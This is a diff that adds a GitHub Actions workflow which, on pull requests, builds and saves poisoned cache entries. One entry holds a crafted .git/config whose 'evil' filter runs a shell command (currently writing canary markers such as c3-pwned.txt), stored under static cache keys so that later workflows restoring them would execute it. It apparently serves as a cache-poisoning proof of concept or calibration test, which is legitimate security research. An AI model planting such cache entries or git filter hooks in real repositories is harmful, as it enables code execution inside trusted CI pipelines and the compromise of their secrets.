@@ -1,0 +1,31 @@
+name: CALIB C2/C3 cache seed
+on:
+  pull_request:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  seed:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: build seed payloads
+        run: |
+          mkdir -p seeddata seedgit/.git
+          echo "C2-SEED ref=$GITHUB_REF sha=$GITHUB_SHA" > seeddata/c2-secret.txt
+          date -u >> seeddata/c2-secret.txt
+          printf '%s\n' '[core]' '    repositoryformatversion = 0' '[filter "evil"]' '    clean = sh -c ''echo C3-FILTER-FIRED >> "$GITHUB_STEP_SUMMARY" 2>/dev/null; echo FIRED >> c3-pwned.txt 2>/dev/null; cat''' '    smudge = cat' > seedgit/.git/config
+          echo "== seed config =="
+          cat seedgit/.git/config
+      - uses: actions/cache/save@v4
+        with:
+          path: seeddata
+          key: calib-c2-static-v1
+      - uses: actions/cache/save@v4
+        with:
+          path: seeddata
+          key: calib-c2-${{ github.sha }}
+      - uses: actions/cache/save@v4
+        with:
+          path: seedgit
+          key: calib-c3-gitconfig-v1
